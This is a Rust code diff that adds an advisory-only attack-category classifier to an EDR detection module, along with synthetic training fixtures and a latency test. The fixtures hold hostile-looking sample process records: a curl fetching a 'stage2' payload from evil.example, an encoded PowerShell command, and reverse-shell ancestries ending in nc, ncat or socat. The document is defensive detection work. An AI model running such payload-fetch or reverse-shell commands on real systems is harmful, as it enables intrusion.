@@ -34,6 +34,10 @@ use hashtrinity::codec::syntax::{Atom, SyntaxTerm};
 use std::collections::{HashMap, HashSet};
 use std::path::{Path, PathBuf};
 use std::sync::Arc;
+// TIM-SPEC.md T4 — advisory-only SOC-dashboard category for EDR findings
+// (§3d, near `edr_pass`). See the module note above `AttackCategory` there
+// for the hard boundary: this NEVER decides `isolated`/enforcement.
+use tim::{Choice, Engine, Example, Verdict as TimVerdict};
 
 /// Lean's `String.trim`, EXACTLY — strips only `{' ', '\t', '\r', '\n'}` from both ends. Verified
 /// against `Init/Data/Char/Basic.lean`'s actual definition of `Char.isWhitespace` (`c = ' ' ||
@@ -927,8 +931,152 @@ fn node_residual(blocklist: &[String], procs: &[Proc], p: &Proc) -> (u32, Vec<St
     (r, why)
 }
 
+// ── TIM-SPEC.md T4: advisory-only SOC-dashboard category ────────────────────
+//
+// IMPORTANT — read before touching anything below: this block adds a SECOND,
+// PURELY ADVISORY label to an `EdrFinding` that has ALREADY been fully
+// decided by the deterministic code above (`node_residual`/`kill_chain_fired`
+// /`fileless_exe`/`suspicious_origin`). `EdrFinding::isolated` (the real
+// enforcement tier — whether talon prints "ISOLATE" and stages `kill_cmd`)
+// is computed EXACTLY as before, by the unmodified `r >= 2` threshold, a few
+// lines below. Nothing in this block is permitted to influence `isolated`,
+// `residual`, or `reasons` — those stay 100% deterministic and auditable, on
+// purpose: a security enforcement gate is not something a probabilistic
+// model should ever make or override (a false negative here is categorically
+// worse than in, say, ticket triage). `soc_category`/`tim_verdict` exist ONLY
+// to make a human reading a report faster — see `EdrFinding`'s own doc.
+
+/// Advisory-only, human-facing bucket for an EDR finding's already-fired
+/// reasons — a coarser, more report-friendly grouping than the raw
+/// `reasons: Vec<String>` list, nothing more. Never read by any enforcement
+/// path; see the module note above.
+#[derive(Choice, Debug, Clone, Copy, PartialEq, Eq)]
+#[tim(
+    instructions = "For an EDR finding that already fired at least one deterministic structural signal, which SOC report bucket best describes it for a human reading a dashboard?"
+)]
+enum AttackCategory {
+    /// Matches a completed server→shell→net-tool ancestry (`kill_chain_fired`).
+    #[tim("The ancestry completed the server-to-shell-to-network-tool chain — command-and-control / reverse shell")]
+    CommandAndControl,
+    /// Matches a fileless/unbacked exe (`fileless_exe`), no completed kill chain.
+    #[tim("A fileless or unbacked executable (deleted inode or memfd) with no completed kill chain — defense evasion")]
+    DefenseEvasion,
+    /// Matches only the weak signals (`suspicious_origin` and/or a blocklist `intel` hit).
+    #[tim("Only a weak signal fired — a world-writable origin path and/or a threat-intel hash hit, no kill chain, no fileless exe — staging or reconnaissance")]
+    StagingRecon,
+}
+
+/// The text `state` tim decides over — the same real, already-computed signals
+/// (`reasons`), plus the exe name and full ancestry chain so the classifier can
+/// pick up on lexical patterns (e.g. `nc`/`ncat`/`socat` at the end of a chain)
+/// beyond the fixed reason labels alone. Used identically at training time and
+/// decision time — the one thing that MUST stay in sync between the two.
+fn edr_category_state(exe: &str, reasons: &[String], chain: &[String]) -> String {
+    format!(
+        "exe={} reasons={} ancestry={}",
+        exe,
+        reasons.join(","),
+        chain.join(">")
+    )
+}
+
+/// Bootstrap label for one training example: a NEW, deliberately simple
+/// mapping (kill-chain > fileless > weak-signal-only) used ONLY to seed the
+/// advisory classifier's training set. This is not, and does not replace,
+/// any pre-existing sangsec heuristic — `AttackCategory` never existed before
+/// this block. It exists so `tim::Engine::distill` has a ground truth to
+/// learn from; the classifier's whole value-add over just hardcoding this
+/// same `if/else` at the call site is generalizing to exe/ancestry text it
+/// was not exactly trained on. Since the output is advisory-only, an
+/// imperfect generalization here has zero security consequence.
+fn bootstrap_attack_category(reasons: &[String]) -> AttackCategory {
+    if reasons.iter().any(|r| r == "killchain") {
+        AttackCategory::CommandAndControl
+    } else if reasons.iter().any(|r| r == "fileless") {
+        AttackCategory::DefenseEvasion
+    } else {
+        AttackCategory::StagingRecon
+    }
+}
+
+/// Labeled training examples for the advisory `AttackCategory` engine.
+///
+/// Only ONE of these is drawn verbatim from an existing sangsec test fixture
+/// (`edr_pass_isolates_a_reverse_shell_ancestry` / the identical ancestry
+/// asserted in `kill_chain_examples_match_the_lean_source_exactly`) — marked
+/// REAL below. sangsec's test suite has no other fixture exercising a
+/// completed kill chain with different binaries, a lone `fileless` hit, or a
+/// lone weak (`origin`/`intel`) hit, so the remaining examples are SYNTHETIC
+/// (fabricated process/ancestry scenarios) per this workspace's
+/// never-fabricate-without-labeling convention. Every SYNTHETIC example's
+/// LABEL is still not a guess: it is produced by calling the real, unmodified
+/// `node_residual`/`ancestry`/`kill_chain_fired` functions on the fabricated
+/// scenario and then applying `bootstrap_attack_category` to their real
+/// output — the scenario is invented, the reasons/label are not.
+fn edr_category_training_examples() -> Vec<Example<AttackCategory>> {
+    // (snapshot TSV, target pid, blocklist, real-or-synthetic tag)
+    let scenarios: &[(&str, &str, &[&str], &str)] = &[
+        // REAL — verbatim from `edr_pass_isolates_a_reverse_shell_ancestry`.
+        ("1\t0\tsystemd\t\n2\t1\tnginx\t\n3\t2\tbash\t\n4\t3\tnc\t\n", "4", &[], "REAL"),
+        // SYNTHETIC — different server/shell/net-tool triplet, same completed
+        // chain shape as the REAL example above (`is_server`/`is_shell`/
+        // `is_net_tool` are the real, unmodified lists).
+        ("1\t0\tsystemd\t\n2\t1\tsshd\t\n3\t2\tzsh\t\n4\t3\tsocat\t\n", "4", &[], "SYNTHETIC"),
+        ("1\t0\tsystemd\t\n2\t1\tapache2\t\n3\t2\tdash\t\n4\t3\tncat\t\n", "4", &[], "SYNTHETIC"),
+        // SYNTHETIC — fileless exe (deleted inode), no completed kill chain.
+        ("1\t0\tsystemd\t\n2\t1\t/usr/bin/updater (deleted)\t\n", "2", &[], "SYNTHETIC"),
+        // SYNTHETIC — memfd fileless variant.
+        ("1\t0\tsystemd\t\n2\t1\tmemfd:payload\t\n", "2", &[], "SYNTHETIC"),
+        // SYNTHETIC — world-writable origin alone, no kill chain, no intel hit.
+        ("1\t0\tsystemd\t\n2\t1\t/tmp/agent-updater\t\n", "2", &[], "SYNTHETIC"),
+        ("1\t0\tsystemd\t\n2\t1\t/dev/shm/loader\t\n", "2", &[], "SYNTHETIC"),
+        // SYNTHETIC — threat-intel hit alone (blocklist IOC substring in cmd),
+        // clean exe path, no kill chain.
+        ("1\t0\tsystemd\t\n2\t1\tcurl\tcurl -s http://evil.example/stage2\n", "2", &["evil.example"], "SYNTHETIC"),
+        ("1\t0\tsystemd\t\n2\t1\tpowershell\tpowershell -enc badbeef\n", "2", &["badbeef"], "SYNTHETIC"),
+    ];
+    scenarios
+        .iter()
+        .map(|&(snap, target_pid, blocklist, tag)| {
+            let procs = parse_procs(snap);
+            let blocklist: Vec<String> = blocklist.iter().map(|s| s.to_string()).collect();
+            let p = procs.iter().find(|q| q.pid == target_pid).unwrap_or_else(|| {
+                panic!("training scenario [{tag}] target_pid {target_pid:?} must exist in its own snapshot")
+            });
+            let (r, reasons) = node_residual(&blocklist, &procs, p);
+            debug_assert!(
+                r >= 1,
+                "training scenario [{tag}] must already be a flagged finding (r>=1) — \
+                 r=0 processes never reach the advisory classifier at all"
+            );
+            let chain = ancestry(&procs, p);
+            let state = edr_category_state(&base_name(&p.exe), &reasons, &chain);
+            let answer = bootstrap_attack_category(&reasons);
+            Example::new(state, answer)
+        })
+        .collect()
+}
+
+/// The distilled advisory engine, built once and cached — `Engine::distill`
+/// runs over a fixed, known-good 8-example training set (see above), so a
+/// runtime failure here would mean the training data itself regressed, not a
+/// transient condition; `expect` surfaces that loudly instead of silently
+/// falling back to no-op advisory labels.
+fn edr_category_engine() -> &'static Engine<AttackCategory> {
+    static ENGINE: std::sync::OnceLock<Engine<AttackCategory>> = std::sync::OnceLock::new();
+    ENGINE.get_or_init(|| {
+        Engine::distill(&edr_category_training_examples())
+            .expect("edr_category_training_examples() is a fixed, known-good training set")
+    })
+}
+
 /// One process's EDR verdict for a snapshot pass — the per-node friction residual, why it fired,
-/// and whether it crosses the isolate threshold (`residual >= 2`).
+/// and whether it crosses the isolate threshold (`residual >= 2`). `isolated`/`residual`/`reasons`
+/// are the real, deterministic enforcement-relevant fields — unchanged by TIM-SPEC.md T4.
+/// `soc_category`/`tim_verdict` are ADVISORY ONLY (see the module note above `AttackCategory`):
+/// a human-facing report label and the raw tim verdict tag, neither read by any enforcement path.
+/// `tim_verdict` (`"Act"`/`"Review"`/`"Escalate"`) is also where a future T5 Flagged-rate
+/// measurement should hook in — see the doc on [`edr_pass`].
 #[derive(Debug, Clone)]
 pub struct EdrFinding {
     pub pid: String,
@@ -936,14 +1084,38 @@ pub struct EdrFinding {
     pub residual: u32,
     pub reasons: Vec<String>,
     pub isolated: bool,
+    /// Advisory-only SOC dashboard category, or `None` when tim escalated (genuinely uncertain —
+    /// deliberately not defaulted to a guess, since there is no enforcement stake to fail safe on
+    /// here; showing "uncertain" is more honest than asserting a specific attacker category).
+    pub soc_category: Option<&'static str>,
+    /// Raw tim verdict tag for this finding's advisory decision: `"Act"`, `"Review"`, or
+    /// `"Escalate"`. T5 (TIM-SPEC.md) should measure the `"Review"` (`ConsensusVerdict::Flagged`)
+    /// rate trend over real traffic here once a recording hook exists — see [`edr_pass`]'s doc.
+    pub tim_verdict: &'static str,
+}
+
+fn attack_category_label(c: AttackCategory) -> &'static str {
+    match c {
+        AttackCategory::CommandAndControl => "command-and-control",
+        AttackCategory::DefenseEvasion => "defense-evasion",
+        AttackCategory::StagingRecon => "staging-recon",
+    }
 }
 
 /// One EDR pass over a snapshot — encircle the process Web (Σ residual over every node), locate
 /// the nonzero nodes. Returns the global residual (0 ⟺ every node secure), the TOTAL node count
 /// in the snapshot (every process, not just the ones that fired — the Web being encircled), and
 /// every node with a nonzero residual (both "inspect" and "isolate" tier — `isolated`
-/// distinguishes them). Pure: no I/O, no printing — the caller (talon's CLI, or any other
-/// consumer) decides how to report and which side effects (kill, kv_set) to apply.
+/// distinguishes them, computed exactly as before TIM-SPEC.md T4). Pure: no I/O, no printing —
+/// the caller (talon's CLI, or any other consumer) decides how to report and which side effects
+/// (kill, kv_set) to apply.
+///
+/// **T5 hook note (TIM-SPEC.md Part 4.3.2):** this function does not itself persist
+/// `EdrFinding::tim_verdict` anywhere — talon's CLI (`src/bin/talon.rs`, the `"edr"` dispatch arm)
+/// is the only current caller, and it does not yet record verdicts across runs. Before T5 can
+/// measure a real Flagged-rate trend, a recording hook (e.g. appending `tim_verdict` to the same
+/// `kv_set`/sec-db path talon already uses for `isolated` findings) needs to be added at that call
+/// site — it does not exist yet as of this change.
 pub fn edr_pass(blocklist: &[String], snap: &str) -> (u32, usize, Vec<EdrFinding>) {
     let procs = parse_procs(snap);
     let node_count = procs.len();
@@ -953,12 +1125,23 @@ pub fn edr_pass(blocklist: &[String], snap: &str) -> (u32, usize, Vec<EdrFinding
         let (r, why) = node_residual(blocklist, &procs, p);
         total += r;
         if r >= 1 {
+            let chain = ancestry(&procs, p);
+            let exe = base_name(&p.exe);
+            let state = edr_category_state(&exe, &why, &chain);
+            let tim_decision = edr_category_engine().decide(&state);
+            let (soc_category, tim_verdict) = match &tim_decision {
+                TimVerdict::Act(c) => (Some(attack_category_label(*c)), "Act"),
+                TimVerdict::Review(c) => (Some(attack_category_label(*c)), "Review"),
+                TimVerdict::Escalate => (None, "Escalate"),
+            };
             findings.push(EdrFinding {
                 pid: p.pid.clone(),
-                exe: base_name(&p.exe),
+                exe,
                 residual: r,
                 reasons: why,
                 isolated: r >= 2,
+                soc_category,
+                tim_verdict,
             });
         }
     }
@@ -2309,6 +2492,43 @@ mod tests {
         assert_eq!(total, 0);
         assert_eq!(node_count, 3);
         assert!(findings.is_empty());
+    }
+
+    /// TIM-SPEC.md 4.2.7 / 4.3.4: "a decision made by tim MUST complete in under 10
+    /// milliseconds when no network call is needed" — measured with `std::time::Instant`, not
+    /// assumed. `soc_category` is advisory-only (see the module note above `AttackCategory`), but
+    /// it still has to be cheap: `edr_pass` calls `edr_category_engine().decide(..)` once per
+    /// flagged node, and a 10ms+ decision would be a "detectable slowdown" per 4.3.4 the moment a
+    /// snapshot has more than a handful of findings. The FIRST call pays `Engine::distill`'s
+    /// one-time training cost (not what this bar is measuring — that's an explicit non-goal, see
+    /// `Engine::distill`'s own doc), so this test warms the cached engine up once before timing.
+    #[test]
+    fn edr_advisory_decision_completes_under_10ms() {
+        let state = edr_category_state(
+            "nc",
+            &["killchain".to_string()],
+            &["systemd".to_string(), "nginx".to_string(), "bash".to_string(), "nc".to_string()],
+        );
+        // Warm-up: pays the one-time `Engine::distill` cost, outside the timed section.
+        let _ = edr_category_engine().decide(&state);
+
+        let start = std::time::Instant::now();
+        let verdict = edr_category_engine().decide(&state);
+        let elapsed = start.elapsed();
+        // Printed (not just asserted) so a real measured number shows up in CI/test logs —
+        // TIM-SPEC.md 4.4.2 insists this bar stay measured, not assumed.
+        println!("edr_category_engine().decide() took {elapsed:?}");
+
+        assert!(
+            elapsed.as_millis() < 10,
+            "tim decision took {elapsed:?}, expected under 10ms (TIM-SPEC.md 4.2.7/4.3.4)"
+        );
+        // Sanity: the warmed-up engine should confidently recognize the exact example it was
+        // trained on (this is the REAL training example — see `edr_category_training_examples`).
+        assert!(
+            matches!(verdict, TimVerdict::Act(AttackCategory::CommandAndControl)),
+            "expected a confident Act(CommandAndControl) on its own training example, got {verdict:?}"
+        );
     }
 
     #[test]
